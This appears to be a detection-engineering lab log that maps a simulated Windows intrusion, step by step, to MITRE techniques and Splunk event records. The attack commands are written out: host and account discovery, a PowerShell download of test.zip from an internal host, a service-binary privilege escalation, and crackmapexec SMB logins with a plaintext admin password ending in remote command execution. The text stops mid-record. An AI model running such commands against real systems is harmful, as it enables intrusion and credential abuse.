+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221601
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x6f4
+	New Process Name:	C:\Windows\System32\HOSTNAME.EXE
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0xb7c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	hostname
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "14"
+COMMAND: "ipconfig"
+MITRE PHASE/TECHNIQUE: "Discovery / T1016 System Network Configuration Discovery"
+RECORD NUMBER: "221602"
+SPLUNK METADATA: time="2026-04-18 21:52:31.328 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:52:31.328 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221602
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x149c
+	New Process Name:	C:\Windows\System32\ipconfig.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0xb7c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	ipconfig
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "15"
+COMMAND: "net user"
+MITRE PHASE/TECHNIQUE: "Discovery / T1087 Account Discovery"
+RECORD NUMBER: "221603"
+SPLUNK METADATA: time="2026-04-18 21:52:39.040 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:52:39.040 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221603
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x1b04
+	New Process Name:	C:\Windows\System32\net.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0xb7c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	net  user
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "15"
+COMMAND: "net user"
+MITRE PHASE/TECHNIQUE: "Discovery / T1087 Account Discovery"
+RECORD NUMBER: "221604"
+SPLUNK METADATA: time="2026-04-18 21:52:39.067 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:52:39.067 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221604
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x1bb4
+	New Process Name:	C:\Windows\System32\net1.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0x1b04
+	Creator Process Name:	C:\Windows\System32\net.exe
+	Process Command Line:	C:\Windows\system32\net1  user
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "16"
+COMMAND: "net localgroup administrators"
+MITRE PHASE/TECHNIQUE: "Discovery / T1069.001 Permission Groups Discovery: Local Groups"
+RECORD NUMBER: "221614"
+SPLUNK METADATA: time="2026-04-18 21:53:38.484 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:53:38.484 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221614
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x20e8
+	New Process Name:	C:\Windows\System32\net.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0xb7c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	net  localgroup administrators
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "16"
+COMMAND: "net localgroup administrators"
+MITRE PHASE/TECHNIQUE: "Discovery / T1069.001 Permission Groups Discovery: Local Groups"
+RECORD NUMBER: "221615"
+SPLUNK METADATA: time="2026-04-18 21:53:38.500 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:53:38.500 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221615
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x15d4
+	New Process Name:	C:\Windows\System32\net1.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0x20e8
+	Creator Process Name:	C:\Windows\System32\net.exe
+	Process Command Line:	C:\Windows\system32\net1  localgroup administrators
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "17"
+COMMAND: "wmic service get name,displayname,pathname,startmode"
+MITRE PHASE/TECHNIQUE: "Discovery / T1007 System Service Discovery"
+RECORD NUMBER: "221617"
+SPLUNK METADATA: time="2026-04-18 21:54:14.156 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:54:14.156 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221617
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x14d0
+	New Process Name:	C:\Windows\System32\wbem\WMIC.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0xb7c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	wmic  service get name,pathname,startmode
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "18"
+COMMAND: "sc qc SplunkForwarder"
+MITRE PHASE/TECHNIQUE: "Discovery / T1007 System Service Discovery"
+RECORD NUMBER: "221970"
+SPLUNK METADATA: time="2026-04-18 22:39:15.831 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 10:39:15.831 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221970
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x8e0
+	New Process Name:	C:\Windows\System32\sc.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0x130c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	sc  qc SplunkForwarder
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "19"
+COMMAND: "icacls "C:\Program Files\SplunkUniversalForwarder\bin\splunkd.exe""
+MITRE PHASE/TECHNIQUE: "Discovery / T1222 File and Directory Permissions Modification / permissions review"
+RECORD NUMBER: "222007"
+SPLUNK METADATA: time="2026-04-18 22:43:16.448 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 10:43:16.448 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=222007
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x1668
+	New Process Name:	C:\Windows\System32\icacls.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0x130c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	icacls  "C:\Program Files\SplunkUniversalForwarder\bin\splunkd.exe"
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "24"
+COMMAND: "iwr http://10.10.10.30:8000/test.zip -o test.zip"
+MITRE PHASE/TECHNIQUE: "Command and Control / T1105 Ingress Tool Transfer"
+RECORD NUMBER: "131248"
+SPLUNK METADATA: time="2026-04-19 18:07:24.310 AEST" host="EMP01" source="WinEventLog:Microsoft-Windows-Sysmon/Operational" sourcetype="WinEventLog:Microsoft-Windows-Sysmon/Operational"
+LOG:
+04/19/2026 06:07:24.310 PM
+LogName=Microsoft-Windows-Sysmon/Operational
+EventCode=3
+EventType=4
+ComputerName=EMP01.adityacorp.local
+User=NOT_TRANSLATED
+Sid=S-1-5-18
+SidType=0
+SourceName=Microsoft-Windows-Sysmon
+Type=Information
+RecordNumber=131248
+Keywords=None
+TaskCategory=Network connection detected (rule: NetworkConnect)
+OpCode=Info
+Message=Network connection detected:
+RuleName: -
+UtcTime: 2026-04-19 08:07:21.875
+ProcessGuid: {3869281f-8d39-69e4-0303-000000002200}
+ProcessId: 6016
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+User: ADITYACORP\User1
+Protocol: tcp
+Initiated: true
+SourceIsIpv6: false
+SourceIp: 10.10.10.20
+SourceHostname: EMP01.adityacorp.local
+SourcePort: 50377
+SourcePortName: -
+DestinationIsIpv6: false
+DestinationIp: 10.10.10.30
+DestinationHostname: -
+DestinationPort: 8000
+DestinationPortName: -
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "27"
+COMMAND: "sc query SplunkForwarder"
+MITRE PHASE/TECHNIQUE: "Discovery / T1007 System Service Discovery"
+RECORD NUMBER: "234861"
+SPLUNK METADATA: time="2026-04-19 18:23:17.414 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 06:23:17.414 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=234861
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x3E8BBA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0xa84
+	New Process Name:	C:\Windows\System32\sc.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0x169c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	sc  query SplunkForwarder
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "28"
+COMMAND: "Expand-Archive test.zip; service binary replacement attempt; shutdown /r /t 0"
+MITRE PHASE/TECHNIQUE: "Persistence/Privilege Escalation Attempt / T1543.003 Windows Service + T1105 Ingress Tool Transfer"
+RECORD NUMBER: "3676"
+SPLUNK METADATA: time="2026-04-19 18:30:02.046 AEST" host="EMP01" source="WinEventLog:Application" sourcetype="WinEventLog:Application"
+LOG:
+04/19/2026 06:30:02.046 PM
+LogName=Application
+EventCode=108
+EventType=4
+ComputerName=EMP01.adityacorp.local
+SourceName=VMTools
+Type=Information
+RecordNumber=3676
+Keywords=Classic
+TaskCategory=None
+OpCode=Info
+Message=The service was stopped.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "30"
+COMMAND: "whoami as NT AUTHORITY\SYSTEM"
+MITRE PHASE/TECHNIQUE: "Privilege Escalation Validation / T1033 System Owner/User Discovery"
+RECORD NUMBER: "235392"
+SPLUNK METADATA: time="2026-04-19 18:37:29.268 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 06:37:29.268 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=235392
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		EMP01$
+	Account Domain:		ADITYACORP
+	Logon ID:		0x3E7
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0xc30
+	New Process Name:	C:\Windows\SysWOW64\whoami.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-16384
+	Creator Process ID:	0x9f4
+	Creator Process Name:	C:\Windows\SysWOW64\cmd.exe
+	Process Command Line:	whoami
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "34"
+COMMAND: "sc query SplunkForwarder"
+MITRE PHASE/TECHNIQUE: "Discovery / T1007 System Service Discovery"
+RECORD NUMBER: "235379"
+SPLUNK METADATA: time="2026-04-19 18:35:43.984 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 06:35:43.984 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=235379
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		EMP01$
+	Account Domain:		ADITYACORP
+	Logon ID:		0x3E7
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0xda8
+	New Process Name:	C:\Windows\SysWOW64\sc.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-16384
+	Creator Process ID:	0x9f4
+	Creator Process Name:	C:\Windows\SysWOW64\cmd.exe
+	Process Command Line:	sc  query SplunkForwarder
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "35"
+COMMAND: "crackmapexec smb 10.10.10.20 -u ITAdmin -p '#!T@dmin123'"
+MITRE PHASE/TECHNIQUE: "Credential Access / Valid Accounts T1078 + Lateral Movement T1021.002 SMB/Windows Admin Shares"
+RECORD NUMBER: "235780"
+SPLUNK METADATA: time="2026-04-19 19:24:38.247 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 07:24:38.247 PM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=235780
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		Yes
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1107
+	Account Name:		ITAdmin
+	Account Domain:		ADITYACORP
+	Logon ID:		0x2146C5
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{00000000-0000-0000-0000-000000000000}
+
+Process Information:
+	Process ID:		0x0
+	Process Name:		-
+
+Network Information:
+	Workstation Name:	-
+	Source Network Address:	10.10.10.30
+	Source Port:		42632
+
+Detailed Authentication Information:
+	Logon Process:		NtLmSsp 
+	Authentication Package:	NTLM
+	Transited Services:	-
+	Package Name (NTLM only):	NTLM V2
+	Key Length:		0
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "36"
+COMMAND: "crackmapexec smb 10.10.10.20 -u ITAdmin -p '#!T@dmin123' --shares"
+MITRE PHASE/TECHNIQUE: "Discovery / T1135 Network Share Discovery"
+RECORD NUMBER: "235827"
+SPLUNK METADATA: time="2026-04-19 19:30:38.939 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 07:30:38.939 PM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=235827
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		Yes
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1107
+	Account Name:		ITAdmin
+	Account Domain:		ADITYACORP
+	Logon ID:		0x229A67
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{00000000-0000-0000-0000-000000000000}
+
+Process Information:
+	Process ID:		0x0
+	Process Name:		-
+
+Network Information:
+	Workstation Name:	-
+	Source Network Address:	10.10.10.30
+	Source Port:		59388
+
+Detailed Authentication Information:
+	Logon Process:		NtLmSsp 
+	Authentication Package:	NTLM
+	Transited Services:	-
+	Package Name (NTLM only):	NTLM V2
+	Key Length:		0
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "37"
+COMMAND: "crackmapexec smb 10.10.10.20 -u ITAdmin -p '#!T@dmin123' -x "whoami""
+MITRE PHASE/TECHNIQUE: "Execution / T1021.002 SMB/Windows Admin Shares + T1059.003 Windows Command Shell"
+RECORD NUMBER: "235885"
+SPLUNK METADATA: time="2026-04-19 19:35:52.351 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 07:35:52.351 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=235885
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
